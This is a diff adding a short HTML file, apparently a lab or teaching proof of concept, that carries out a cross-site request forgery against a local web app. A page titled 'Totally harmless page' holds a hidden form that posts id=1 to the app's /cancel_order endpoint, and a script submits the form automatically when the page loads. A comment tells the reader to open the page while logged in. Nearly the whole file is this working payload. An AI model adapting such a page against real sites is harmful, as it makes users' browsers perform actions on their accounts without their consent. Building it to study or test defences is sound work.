@@ -1,0 +1,6 @@
+<!-- Open in the same browser while logged in to http://localhost:5000 -->
+<h1>Totally harmless page</h1>
+<form id="f" action="http://localhost:5000/cancel_order" method="POST">
+  <input type="hidden" name="id" value="1">
+</form>
+<script>document.getElementById("f").submit()</script>
